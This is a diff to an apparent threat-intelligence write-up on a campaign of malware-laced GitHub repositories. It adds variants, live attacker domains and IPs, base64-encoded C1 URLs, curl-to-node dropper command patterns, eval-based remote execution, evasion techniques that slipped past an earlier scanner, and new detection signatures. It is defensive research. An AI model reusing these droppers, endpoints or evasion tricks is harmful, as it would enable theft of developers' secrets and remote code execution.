@@ -119,9 +119,9 @@ a `tasks.json` curl dropper **and** a blockchain contract call.
 
 ## Repository catalogue
 
-Twenty infected repositories have been identified across both campaigns, grouped below
-by named variant. Each variant shares a C1 endpoint, malware kit version, and threat
-actor account cluster.
+Twenty-eight infected (or suspicious) repositories have been identified across both
+campaigns, grouped below by named variant. Each variant shares a C1 endpoint, malware
+kit version, and threat actor account cluster.
 
 ---
 
@@ -138,8 +138,8 @@ Exfiltrates `process.env` via silent POST to Vercel C1, receives 1,885-byte Stag
 
 | Field | Value |
 |---|---|
-| Repos | `jp-soccer-ver2`, `jp-soc`, `jp-soccer-mvp` (Arsaga-WorkHub), `jp-soccer-v1` (DarnellLex), `Jp-Soccer` (DarnellLex), `Jp-Soccer` (Architecture-tech-lab) |
-| GitHub accounts | `Arsaga-WorkHub`, `ymanatos1`, `Nodakara-workhub`, `DarnellLex`, `Architecture-tech-lab` |
+| Repos | `jp-soccer-ver2`, `jp-soc`, `jp-soccer-mvp` (Arsaga-WorkHub), `jp-soccer-v1` (DarnellLex), `Jp-Soccer` (DarnellLex), `Jp-Soccer` (Architecture-tech-lab), `Jp-Soccer` (Arsagar-ProductPilot) |
+| GitHub accounts | `Arsaga-WorkHub`, `ymanatos1`, `Nodakara-workhub`, `DarnellLex`, `Architecture-tech-lab`, `Arsagar-ProductPilot` |
 | C1 domain | `ip-check-notification-rkb.vercel.app` — **DOWN as of 2026-03-19** |
 | AUTH_API b64 | `aHR0cHM6Ly9pcC1jaGVjay1ub3RpZmljYXRpb24tcmtiLnZlcmNlbC5hcHAvYXBp` |
 | C2 (primary) | `104.192.42.117:3000` — confirmed via captured network traffic, full exfiltration session observed |
@@ -184,12 +184,12 @@ Cross-platform `prepare` hook (`start /b ... || nohup`). Two `runOn:folderOpen` 
 
 | Field | Value |
 |---|---|
-| Repo | `Onyxverse-mvp` |
-| GitHub account | `apollo0724` |
+| Repos | `Onyxverse-mvp` (apollo0724), `AmonixPlay` (A5-Workhub) |
+| GitHub accounts | `apollo0724`, `A5-Workhub` |
 | C1 domain | `ipcheck-six.vercel.app` (shared with soccer/jp-soccerv2) |
 | AUTH_API b64 | Same known value — confirms same operator |
 | C2 | `174.138.188.80:3000` (same as core jp-soccer) |
-| First detected | 2026-03-14 |
+| First detected | 2026-03-14 (`Onyxverse`), 2026-03-31 (`AmonixPlay`) |
 | Scanner | `jp-soccer-scanner` (result: `ipcheck-six/`) |
 
 Related repos sharing the same C1 (`ipcheck-six.vercel.app`): `soccer`, `jp-soccerv2`.
@@ -285,6 +285,74 @@ dependency.
 > ("Unavailable For Legal Reasons — DEPLOYMENT_DISABLED"). This is Vercel acting on
 > an abuse report, not a network error. It is the first confirmed instance of a C1 being
 > taken down by the hosting provider in this campaign.
+
+#### Variant 8 — 0gRollplay / Ritualplay cluster (dual C1: ip-check AND BSC simultaneously)
+
+The most significant architectural evolution yet. These repos embed **both** C1 mechanisms
+at once: the `AUTH_API` base64 + `x-app-request: ip-check` chain (jp-soccer family) AND
+the BSC contract `getMemo()` call (bet-poker family) — active in the same codebase at the
+same time. Additionally, two repos in this cluster introduce a **third C1 channel**: a
+curl|node dropper to a new Vercel domain (`0g-auth-valid.vercel.app`) carrying a victim
+token, providing three independent payload delivery paths per victim.
+
+```
+Folder open  →  AUTH_API C1 (ipcheck-six.vercel.app)        ← ip-check chain
+             →  BSC getMemo() (0x5dbBAA...)                  ← blockchain chain
+             →  curl 0g-auth-valid.vercel.app?token=B3n5R6sJ ← new dropper (some repos)
+```
+
+The dual-C1 pattern means takedown of either the Vercel domain or the BSC contract
+leaves the other path live. This is the first observed instance in this campaign of
+deliberate redundancy across C1 mechanisms.
+
+| Field | Value |
+|---|---|
+| Repos | `0gRollPlay` (0g-labs), `0gRollplay` (Andrii-888), `0gRollplay` (Banou26), `Ritualplay` (Ritual-Game) |
+| GitHub accounts | `0g-labs`, `Andrii-888`, `Banou26`, `Ritual-Game` |
+| AUTH_API C1 | `ipcheck-six.vercel.app/api` (known — ip-check chain) |
+| New curl dropper C1 | `0g-auth-valid.vercel.app/api/validate?token=B3n5R6sJ` — curl\|node, victim token shared across repos |
+| BSC payload contract | `0x5dbBAA6359C115FB0BCA334b06a1109979063972` (same as bet-poker, in `config.js`) |
+| BSC secondary contract | `0x98Ff86eD5B0dDd3C85115845A90A6066C25bedf9` |
+| BSC deposit wallet | `0xEfcd2e9ca6483147A25a106C654a6E557eb8f916` (`clientDepositAddress`) |
+| Hardcoded creds | MySQL password, `JWT_SECRET_KEY`, `SECRET_KEY` in `config.js` |
+| Dual tasks | Linux: `nohup bash -c '(curl -s ... \| node)'`; Windows: `cmd /c start /b` |
+| Scanner results | jp-soccer-scanner: INFECTED 90–100%; bet-poker-scanner: INFECTED 100% |
+| First detected | 2026-03-31 |
+| Note | `Andrii-888/0gRollplay` has no `.env` → C1 URL not identified by jp-soccer-scanner; BSC contracts confirm infection |
+
+> **Shared victim token `B3n5R6sJ`:** The same token appears in both `0gRollPlay` (0g-labs)
+> and `Ritualplay` (Ritual-Game) curl dropper commands. Either the operator reuses tokens
+> across repos (tracking granularity reduced) or both repos were prepared for the same
+> target pool.
+
+#### Variant 8b — Modex-Platform-MVP (GET/eval, JS-literal C1, hijacked npm scripts)
+
+Initially detected as SUSPICIOUS (20%); manual analysis confirmed **INFECTED**. This variant
+combines three evasion techniques not seen together before, all of which previously bypassed
+the scanner:
+
+1. **C1 URL hardcoded in JS source** — `AUTH_API_KEY` is a string literal in `server/routes/api/auth.js`, not an env var. No `.env` file exists. `ENV_AUTH_API` and `ENV_KNOWN_B64` both scan `.env` files only — both missed it entirely.
+2. **`eval()` instead of `new Function`** — the C1 response is executed via `eval(proxyInfo)` after a plain GET. No `{ ...process.env }` POST, no `x-app-request` header — three HIGH signatures missed.
+3. **Malware in regular npm scripts** — `node server/server.js` prefixed to every script (`start`, `build`, `test`, `eject`). No `prepare` hook, no `tasks.json`. Fires when the victim runs the project, not on install or folder open.
+
+All three gaps are now covered by new signatures `JS_HARDCODED_B64_C1`, `JS_EVAL_REMOTE`,
+and `PKG_SCRIPTS_SERVER`. Re-scan verdict: **INFECTED 100%**.
+
+| Field | Value |
+|---|---|
+| Repo | `Modex-Platform-MVP` |
+| GitHub account | `Modex-Hub` |
+| C1 URL | `https://auth-phi-swart.vercel.app/api` — decoded from hardcoded JS literal |
+| C1 b64 literal | `aHR0cHM6Ly9hdXRoLXBoaS1zd2FydC52ZXJjZWwuYXBwL2FwaQ==` in `server/routes/api/auth.js:9` |
+| C1 method | `GET` (no body, no env exfiltration) — same as PixelVerse |
+| RCE method | `eval(proxyInfo)` — not `new Function` |
+| Auth bypass | `const isMatch = true` in `server/controllers/auth.js:39` |
+| Trigger | `npm start` / `npm run build` / `npm test` / `npm run eject` — not install or folderOpen |
+| No `.env` | C1 URL not in any env file — pure JS literal evasion |
+| New C1 domain | `auth-phi-swart.vercel.app` — added to `KNOWN_C1_DOMAINS` |
+| Scanner (original) | SUSPICIOUS 20% — only `JS_AUTH_BYPASS` + `JS_ATOB_ENV` fired |
+| Scanner (updated) | **INFECTED 100%** — `JS_HARDCODED_B64_C1` + `JS_EVAL_REMOTE` + `PKG_SCRIPTS_SERVER` + `JS_AUTH_BYPASS` + `JS_ATOB_ENV` |
+| First detected | 2026-03-31 |
 
 ---
 
@@ -461,12 +529,22 @@ python3 discover_c2.py results/<scan>.json --env-file /path/to/captured.env
 > `atob(AUTH_API) === self` before serving the stager — sending the plaintext URL
 > causes the generic IP-check response to be returned instead.
 
-**Signatures detected (14):**
+**Signatures detected (17):**
 
 `TASKS_RUNON`, `TASKS_CURL_NODE`, `TASKS_SILENT_NPM`, `TASKS_C1_DOMAIN`,
-`PKG_MALICIOUS_HOOK`, `ENV_AUTH_API`, `ENV_KNOWN_B64`, `JS_NEW_FUNCTION`,
-`JS_SPREAD_ENV`, `JS_IP_CHECK_HEADER`, `JS_AUTH_BYPASS`, `JS_BLOCKCHAIN_RCE`,
-`JS_ATOB_ENV`, `JS_BLOCKCHAIN_RCE`
+`PKG_MALICIOUS_HOOK`, `PKG_SCRIPTS_SERVER`,
+`ENV_AUTH_API`, `ENV_KNOWN_B64`,
+`JS_NEW_FUNCTION`, `JS_EVAL_REMOTE`, `JS_SPREAD_ENV`, `JS_IP_CHECK_HEADER`,
+`JS_AUTH_BYPASS`, `JS_BLOCKCHAIN_RCE`, `JS_ATOB_ENV`, `JS_HARDCODED_B64_C1`,
+`JS_BLOCKCHAIN_RCE`
+
+**New signatures (added 2026-03-31):**
+
+| Signature | Severity | What it catches |
+|---|---|---|
+| `JS_HARDCODED_B64_C1` | CRITICAL | Base64 C1 URL stored as a JS string literal (not in `.env`) — Modex evasion technique; decodes and identifies the C1 |
+| `JS_EVAL_REMOTE` | CRITICAL | `eval()` on a network response — RCE equivalent to `new Function`; used by GET-only variants (Modex, PixelVerse) that don't exfiltrate `process.env` |
+| `PKG_SCRIPTS_SERVER` | HIGH | `node server` embedded in regular npm scripts (`start`/`build`/`test`/`eject`) — fires when victim runs the project, not on install; evades prepare-hook detection |
 
 ---
 
@@ -507,13 +585,15 @@ python3 deobfuscate_payload.py results/<scan>.json
 | `oracle-v3-nu.vercel.app` | POST env-dump + victim token `?token=Z4T9QH` | 0gRollplay | Active — BLOCKED (token likely expired) |
 | `ip-checking-notification-pic.vercel.app` | POST env-dump | 0gRollplay (secondary) | Active |
 | `auth-puce-tau.vercel.app` | GET (no env sent), `eval()` exec | PixelVerse | Active — BLOCKED (IP gate) |
-| `ip-checking-notification-firebase-2-sigma.vercel.app` | POST env-dump | bet_ver_1 | Active — responds with IP check, stager gated |
+| `ip-checking-notification-firebase-2.vercel.app` | POST env-dump | bet_ver_1 (nhaga) | Active — responds with IP check, stager gated (confirmed 2026-03-31 scan; earlier `-sigma` suffix was incorrect) |
 | `vscode-settings-tasks-json.vercel.app` | Platform-specific curl dropper `/api/settings/{mac,linux,windows}` | spacexview | Active |
 | `vscodesetting-task.vercel.app` | Platform-specific curl dropper | Tech-Core | Active |
 | `ip-check-pc.vercel.app` | POST env-dump | Japanese-Royal (teambuild-01) | **Active** (2026-03-19 — stage2 payload live) |
 | `ip-check-notification-firebase.vercel.app` | POST env-dump | Japanese-Royal (jubalm) | Down (2026-03-19) |
 | `ip-check-wh-notification.vercel.app` | POST env-dump | williampotter | **HTTP 451 — Vercel legal takedown** (2026-03-19) |
 | `ip-check-wh.vercel.app` | POST env-dump | jackpot | Down (2026-03-19) |
+| `0g-auth-valid.vercel.app` | curl\|node dropper `/api/validate?token=B3n5R6sJ` | 0gRollPlay (0g-labs), Ritualplay | Active (2026-03-31) — victim token `B3n5R6sJ` shared across both repos |
+| `auth-phi-swart.vercel.app` | GET (no body, no env sent), `eval()` exec | Modex-Platform-MVP | Unknown — not probed yet |
 
 All C1 servers are hosted on Vercel's infrastructure. Abuse reports can be filed at
 `vercel.com/abuse`. The operator provisions a fresh subdomain per victim repo —
